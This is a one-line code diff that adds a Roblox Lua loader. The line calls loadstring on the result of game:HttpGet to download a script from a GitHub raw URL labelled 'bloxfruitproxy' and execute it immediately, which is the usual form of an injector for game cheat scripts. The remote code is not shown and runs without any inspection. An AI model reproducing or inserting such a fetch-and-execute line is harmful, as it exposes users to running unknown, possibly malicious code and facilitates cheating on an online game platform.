@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Cryptic351/luastudio21/refs/heads/main/bloxfruitproxy"))()
